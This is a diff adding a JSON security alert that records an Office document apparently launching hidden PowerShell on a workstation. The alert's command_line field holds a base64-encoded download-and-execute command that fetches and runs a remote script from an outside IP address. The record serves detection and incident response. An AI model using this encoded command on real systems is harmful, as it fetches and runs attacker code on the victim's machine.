@@ -1,0 +1,23 @@
+{
+  "alert_id": "SIEM-2026-08421",
+  "timestamp": "2026-12-19T05:14:22Z",
+  "rule_name": "Suspicious Encoded PowerShell Downloading Remote Payload",
+  "source": "Windows Sysmon (Event ID 1)",
+  "host": {
+    "hostname": "FIN-WKSTN-042",
+    "internal_ip": "10.20.4.118",
+    "os": "Windows 11 Enterprise"
+  },
+  "user": "CORP\\r.sharma",
+  "process": {
+    "parent_image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "command_line": "powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA4ADUALgAyADIAMAAuADEAMAAxAC4AMQAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA",
+    "sha256": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"
+  },
+  "network": {
+    "destination_ip": "185.220.101.1",
+    "destination_port": 443,
+    "url": "http://185.220.101.1/payload.ps1"
+  }
+}
